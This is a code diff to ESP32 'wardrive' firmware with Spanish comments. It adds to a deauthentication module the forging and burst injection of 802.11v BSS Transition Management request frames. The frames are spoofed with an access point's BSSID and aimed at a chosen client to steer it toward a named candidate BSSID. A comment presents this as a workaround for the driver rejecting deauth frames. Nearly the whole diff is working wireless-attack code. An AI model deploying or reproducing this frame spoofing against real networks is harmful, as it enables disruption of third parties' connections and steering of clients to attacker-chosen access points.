@@ -31,6 +31,10 @@ static uint32_t s_total_frames = 0;
 
 static deauth_cycle_stats_t s_cycle;
 
+/* Colas y resultados BTM (802.11v): ver deauth_tx.h. */
+static QueueHandle_t s_btm_queue = NULL;
+static btm_result_t s_btm_result;
+
 /* Resultado de la última ráfaga (consulta diferida por el canal de control). */
 static deauth_result_t s_last_result;
 
@@ -54,9 +58,16 @@ typedef struct __attribute__((packed)) {
 void deauth_tx_init(void)
 {
     memset(&s_cycle, 0, sizeof(s_cycle));
+    memset(&s_last_result, 0, sizeof(s_last_result));
     s_queue = xQueueCreate(DEAUTH_QUEUE_DEPTH, sizeof(deauth_request_t));
     if (s_queue == NULL) {
         ESP_LOGE(TAG, "Sin memoria para la cola de deauth");
+    }
+    /* Cola BTM independiente: permite pedir un BTM sin gastar la cuota de
+     * deauth (que en el C5 no sirve de nada porque el driver la rechaza). */
+    s_btm_queue = xQueueCreate(DEAUTH_QUEUE_DEPTH, sizeof(btm_request_t));
+    if (s_btm_queue == NULL) {
+        ESP_LOGW(TAG, "Sin memoria para la cola BTM");
     }
 }
 
@@ -267,6 +278,130 @@ bool deauth_tx_last_probe(deauth_probe_t *out)
     return true;
 }
 
+/* ---------------- BTM: BSS Transition Management (802.11v) ----------------
+ *
+ * Formato de la Action frame (IEEE 802.11-2016, 9.6.13 / Figura 9-687):
+ *
+ *   [MAC header 24 B] [categoria=7] [action=7] [token] [mode] [disassoc_tmr]
+ *   [validity_interval] [opclass] [lista de candidatos] [optional subelements]
+ *
+ * Cada candidato: [BSSID 6][BSSID info 1][opclass 1][channel 1][phy 1]
+ *
+ * Se envía como "no protegida" (Protected bit = 0), que es lo que los clientes
+ * aceptan antes de asociar; BTM se cursa dentro de una sesión ya cifrada, así
+ * que los clientes estrictos (PMF obligatorio) la descartarán. Es una
+ * aproximación: no se firma con MIC.
+ */
+
+#define BTM_CATEGORY_WNM   7
+#define BTM_ACTION_BTM_REQ 7
+
+typedef struct __attribute__((packed)) {
+    uint8_t frame_ctrl[2];  /* 0xD0 0x00: management, action */
+    uint16_t duration;
+    uint8_t addr1[6];       /* cliente destino */
+    uint8_t addr2[6];       /* BSSID ("venimos del AP") */
+    uint8_t addr3[6];       /* BSSID */
+    uint16_t seq_ctrl;
+    /* cuerpo de la action frame */
+    uint8_t category;       /* 7 = WNM */
+    uint8_t action;         /* 7 = BSS Transition Management Request */
+    uint8_t dialog_token;
+    uint8_t request_mode;   /* bit0=Preferred Candidate Set incluido */
+    uint16_t disassoc_timer;
+    uint8_t validity_interval;
+    /* un candidato único */
+    uint8_t cand_bssid[6];
+    uint8_t cand_bssid_info;
+    uint8_t cand_opclass;
+    uint8_t cand_channel;
+    uint8_t cand_phy;
+} btm_action_t;
+
+bool btm_tx_enqueue(const btm_request_t *req)
+{
+    if (s_btm_queue == NULL || req == NULL || req->count == 0) {
+        return false;
+    }
+    return xQueueSend(s_btm_queue, req, 0) == pdTRUE;
+}
+
+bool btm_tx_last_result(btm_result_t *out)
+{
+    if (out == NULL || s_btm_result.seq == 0) {
+        return false;
+    }
+    *out = s_btm_result;
+    return true;
+}
+
+/* Ejecuta las peticiones BTM encoladas (llamado desde el task de escaneo). */
+void btm_tx_service(void)
+{
+    if (s_btm_queue == NULL) {
+        return;
+    }
+    btm_request_t req;
+    while (xQueueReceive(s_btm_queue, &req, 0) == pdTRUE) {
+        uint8_t canal_actual = 0;
+        wifi_second_chan_t segundo = WIFI_SECOND_CHAN_NONE;
+        bool asociada = (esp_wifi_get_channel(&canal_actual, &segundo) == ESP_OK);
+
+        wifi_mgr_lock_channel(req.channel);
+
+        btm_action_t t = {0};
+        t.frame_ctrl[0] = 0xD0;   /* management, action */
+        t.frame_ctrl[1] = 0x00;
+        t.duration = 0;
+        memcpy(t.addr1, req.sta, 6);
+        memcpy(t.addr2, req.bssid, 6);
+        memcpy(t.addr3, req.bssid, 6);
+        t.seq_ctrl = 0;
+        t.category = BTM_CATEGORY_WNM;
+        t.action = BTM_ACTION_BTM_REQ;
+        t.dialog_token = 1;
+        t.request_mode = 0x01;      /* Preferred Candidate Set incluido */
+        t.disassoc_timer = 0x0000;  /* no forzar desasociación explícita */
+        t.validity_interval = 0xFF; /* sin caducidad */
+        memcpy(t.cand_bssid, req.cand, 6);
+        /* BSSID info: bit0 = preferido, sin "abridged" ni perfil */
+        t.cand_bssid_info = 0x01;
+        t.cand_opclass = req.cand_opclass ? req.cand_opclass : 81;
+        t.cand_channel = req.cand_chan;
+        t.cand_phy = 0;             /* sin restricción de tipo PHY */
+
+        uint32_t enviadas = 0;
+        int32_t ultimo_err = 0;
+        for (uint8_t i = 0; i < req.count; i++) {
+            esp_err_t e = esp_wifi_80211_tx(WIFI_IF_STA, &t, sizeof(t), false);
+            if (e == ESP_OK) {
+                enviadas++;
+            } else {
+                ultimo_err = (int32_t)e;
+            }
+            vTaskDelay(pdMS_TO_TICKS(CONFIG_WARDRIVE_DEAUTH_BURST_SPACING_MS));
+        }
+
+        s_btm_result.seq++;
+        s_btm_result.frames = enviadas;
+        s_btm_result.requested = req.count;
+        s_btm_result.last_err = ultimo_err;
+        memcpy(s_btm_result.sta, req.sta, 6);
+
+        ESP_LOGW(TAG, "BTM enviado: %u/%u action frames -> %02X:%02X:%02X:%02X:%02X:%02X "
+                 "(ch %u, err %d)",
+                 (unsigned)enviadas, (unsigned)req.count,
+                 req.sta[0], req.sta[1], req.sta[2],
+                 req.sta[3], req.sta[4], req.sta[5],
+                 (unsigned)req.channel, (int)ultimo_err);
+
+        wifi_mgr_unlock_channel();
+        if (asociada && canal_actual >= 1) {
+            esp_wifi_set_channel(canal_actual, segundo);
+        }
+        wifi_mgr_resume_connect_after_scan();
+    }
+}
 #else /* !CONFIG_WARDRIVE_DEAUTH_ENABLE: stubs inertes */
 
 #include <string.h>
@@ -288,5 +423,8 @@ void deauth_tx_probe(deauth_probe_t *out)
     }
 }
 bool deauth_tx_last_probe(deauth_probe_t *out) { (void)out; return false; }
+bool btm_tx_enqueue(const btm_request_t *req) { (void)req; return false; }
+bool btm_tx_last_result(btm_result_t *out) { (void)out; return false; }
+void btm_tx_service(void) {}
 
 #endif /* CONFIG_WARDRIVE_DEAUTH_ENABLE */
